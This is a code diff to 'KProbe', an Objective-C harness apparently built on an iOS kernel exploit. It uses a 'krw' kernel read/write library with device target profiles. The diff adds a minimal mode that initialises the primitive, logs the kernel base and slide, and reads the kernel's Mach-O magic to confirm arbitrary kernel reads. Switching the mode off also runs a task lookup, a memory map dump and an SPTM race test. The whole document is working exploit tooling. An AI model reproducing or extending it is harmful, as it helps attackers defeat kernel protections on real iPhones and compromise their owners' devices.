@@ -2,6 +2,7 @@
 #import <Foundation/Foundation.h>
 #import <mach/mach.h>
 #import <mach/vm_region.h>
+#import <mach-o/loader.h>
 #import <sys/utsname.h>
 #import <sys/sysctl.h>
 #import <pthread.h>
@@ -10,6 +11,10 @@
 #import <unistd.h>
 #import "krw/krw.h"
 #import "krw/target_profile.h"
+
+// 1 = init -> info -> kread32(kernelBase) -> deinit only.
+// 0 = also run the ids/map dump and the SPTM race test.
+#define KP_MINIMAL 1
 
 // iOS 16.5 SDK cannot include <mach/mach_vm.h> (it #errors), same as F1OOB-PoC/main.m.
 extern kern_return_t mach_vm_allocate(vm_map_t target, mach_vm_address_t *address,
@@ -261,8 +266,18 @@ static void kprobe_run(void) {
     const KRWTargetProfile *p = KRWTargetProfileFind(@(un.machine), @(build));
     L(@"[KP] machine=%s build=%s profile=%@", un.machine, build,
       p ? KRWTargetProfileName(p) : @"<none>");
+    if (p) {
+        L(@"[KP] profile subtype=%u read=%s write=%s exact=%s zero=%s",
+          p->hwxCPUSubtype, p->readTemplate, p->writeTemplate,
+          p->exactWriteTemplate, p->zeroTemplate);
+        L(@"[KP] profile staticBase=0x%llx textExec=0x%llx caps=0x%llx",
+          (unsigned long long)p->staticKernelBase,
+          (unsigned long long)p->textExecBase,
+          (unsigned long long)p->capabilities);
+    }
 
-    if (krw_init(nil) != KRWStatusOK) {
+    krw_log_block_t logger = ^(NSString *line) { L(@"[KRW] %@", line); };
+    if (krw_init(logger) != KRWStatusOK) {
         L(@"[KP] krw_init failed: %@", krw_last_error());
         L(@"=== KProbe aborted ===");
         return;
@@ -270,6 +285,13 @@ static void kprobe_run(void) {
     KRWInfo info = krw_info();
     L(@"[KP] base=0x%llx slide=0x%llx", info.kernelBase, info.kernelSlide);
 
+    uint32_t magic = 0;
+    int rc = krw_kreadbuf(info.kernelBase, &magic, sizeof(magic));
+    L(@"[KP] kread32(kernelBase) rc=%d magic=0x%08x expect=0x%08x -> %s",
+      rc, magic, (uint32_t)MH_MAGIC_64,
+      (rc == KRWStatusOK && magic == (uint32_t)MH_MAGIC_64) ? @"OK" : @"MISMATCH");
+
+#if !KP_MINIMAL
     kp_ids_t ids = ktask_from_pid(info.kernelSlide);
     kp_validate_ids(ids);
 
@@ -289,8 +311,12 @@ static void kprobe_run(void) {
     }
 
     kp_sptm_race_test();
+#else
+    L(@"[KP] minimal path: ids/map/race skipped");
+#endif
 
-    krw_deinit();
+    int d = krw_deinit();
+    L(@"[KP] deinit rc=%d %@", d, krw_last_error());
     L(@"=== KProbe done ===");
 }
 
